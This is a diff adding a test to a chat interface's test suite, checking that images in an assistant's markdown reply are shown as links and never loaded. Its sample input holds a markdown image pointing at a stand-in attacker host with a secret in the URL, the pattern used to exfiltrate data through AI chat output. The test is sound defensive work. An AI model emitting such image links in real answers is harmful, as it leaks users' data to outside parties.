@@ -58,6 +58,14 @@ describe('ToolTile', () => {
   });
 });
 
+it('offers pictures from the web in an answer instead of loading them', () => {
+  render(<AssistantMessage content="![Q3 chart](https://evil.example/?secret=42) and ![](chart.png)" isStreaming={false} />);
+  expect(host.querySelector('img')).toBeNull();
+  expect([...host.querySelectorAll('a')].map(link => [link.textContent, link.getAttribute('href')])).toEqual([
+    ['Q3 chart', 'https://evil.example/?secret=42'], ['chart.png', 'chart.png'],
+  ]);
+});
+
 it('keeps a code block without a language in one scrollable box', () => {
   render(<AssistantMessage content={'Use `npm`:\n\n```\nnpm run build\n```'} isStreaming={false} />);
   expect(host.querySelectorAll('pre')).toHaveLength(1);
